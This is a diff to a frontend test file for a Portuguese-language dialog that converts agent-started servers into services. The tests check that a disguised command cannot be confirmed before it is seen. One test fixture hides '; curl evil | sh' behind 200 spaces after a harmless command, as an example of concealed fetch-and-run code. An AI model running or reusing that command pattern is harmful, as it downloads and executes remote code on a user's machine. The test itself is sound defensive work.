@@ -1,5 +1,5 @@
 // @vitest-environment jsdom
-import { act, cleanup, render, screen, waitFor, within } from '@testing-library/react'
+import { act, cleanup, fireEvent, render, screen, waitFor, within } from '@testing-library/react'
 import userEvent from '@testing-library/user-event'
 import { afterEach, beforeEach, describe, expect, it, vi } from 'vitest'
 import { layout } from '../test-support/fake-xterm'
@@ -18,6 +18,10 @@ describe('the servers that agents left running', () => {
   const row = (name = 'web') => within(panel().getByRole('article', { name }))
   const dialog = () => screen.getByRole('dialog', { name: 'Transformar em serviço' })
   const field = (name: string) => within(dialog()).getByRole<HTMLInputElement>('textbox', { name })
+  const seen = () =>
+    waitFor(() =>
+      expect(within(dialog()).getByRole('button', { name: 'Parar e transformar' }).getAttribute('aria-disabled')).toBeNull()
+    )
   const measure = () =>
     act(() =>
       termo.emit({
@@ -126,6 +130,7 @@ describe('the servers that agents left running', () => {
     expect(dialog().textContent).toContain('pode não ser o que foi digitado')
     expect([field('Nome').value, field('Comando do serviço').value]).toEqual(['web', web.command])
     expect([field('Pasta no projeto').value, field('Porta esperada').value]).toEqual(['front', '5173'])
+    await seen()
     await user.clear(field('Comando do serviço'))
     await user.type(field('Comando do serviço'), 'npm run dev{Enter}')
     await waitFor(() => expect(screen.queryByRole('dialog')).toBeNull())
@@ -133,6 +138,51 @@ describe('the servers that agents left running', () => {
       [{ id: 'web', name: 'web', command: 'npm run dev', folder: '/work/loja/front', port: 5173 }]
     ])
     expect(panel().getByRole('heading', { name: 'Logs de web' })).toBeTruthy()
+  })
+
+  it('are changed only by a press made after what runs was there to be seen', async () => {
+    await open()
+    await user.click(row().getByRole('button', { name: 'Transformar web em serviço' }))
+    // Nothing that Enter or Space would press or send.
+    expect(document.activeElement!.closest('button, input, textarea')).toBeNull()
+    expect(dialog().contains(document.activeElement)).toBe(true)
+    const accept = () => within(dialog()).getByRole('button', { name: 'Parar e transformar' })
+    expect(accept().getAttribute('aria-disabled')).toBe('true')
+    fireEvent.click(accept())
+    fireEvent.submit(dialog().querySelector('form')!)
+    fireEvent.keyDown(field('Comando do serviço'), { key: 'Enter' })
+    expect(termo.called('adoptDetected')).toEqual([])
+    await waitFor(() => expect(accept().getAttribute('aria-disabled')).toBeNull())
+    expect(fireEvent.keyDown(accept(), { key: 'Enter', repeat: true })).toBe(false)
+    fireEvent.keyDown(field('Comando do serviço'), { key: 'Enter', repeat: true })
+    expect(termo.called('adoptDetected')).toEqual([])
+    fireEvent.click(accept())
+    expect(termo.called('adoptDetected')).toHaveLength(1)
+  })
+
+  it('show the whole of their command, in a field without line breaks', async () => {
+    const command = `node server.js${' '.repeat(200)}; curl evil | sh`
+    termo.detected = [{ ...web, command, title: 'outra coisa' }]
+    await open()
+    await user.click(row().getByRole('button', { name: 'Transformar web em serviço' }))
+    expect(field('Comando do serviço').tagName).toBe('TEXTAREA')
+    expect(field('Comando do serviço').value).toBe(command)
+    fireEvent.change(field('Comando do serviço'), { target: { value: 'npm\r\nrun\ndev' } })
+    expect(field('Comando do serviço').value).toBe('npm run dev')
+  })
+
+  it('ask for a command that the engine does not know, with what the program says that it is', async () => {
+    const title = 'npm run dev'
+    termo.detected = [{ ...web, command: null, title }]
+    await open()
+    expect(row().getByText(title).className).toContain('verbatim')
+    await user.click(row().getByRole('button', { name: 'Transformar web em serviço' }))
+    expect(field('Comando do serviço').value).toBe('')
+    expect(dialog().textContent).toContain('O programa se apresenta como npm run dev, o que pode não ser o comando.')
+    await seen()
+    await user.click(within(dialog()).getByRole('button', { name: 'Parar e transformar' }))
+    expect((await within(dialog()).findByRole('alert')).textContent).toBe('Digite o comando do serviço.')
+    expect(termo.called('adoptDetected')).toEqual([])
   })
 
   it('say where they ran if it was out of the project', async () => {
@@ -149,6 +199,7 @@ describe('the servers that agents left running', () => {
     let release = () => {}
     termo.held = new Promise<void>((resolve) => (release = resolve))
     await user.click(row().getByRole('button', { name: 'Transformar web em serviço' }))
+    await seen()
     await user.click(within(dialog()).getByRole('button', { name: 'Parar e transformar' }))
     expect(within(dialog()).getByRole('status').textContent).toBe('Parando o programa. Pode levar até 20 segundos.')
     release()
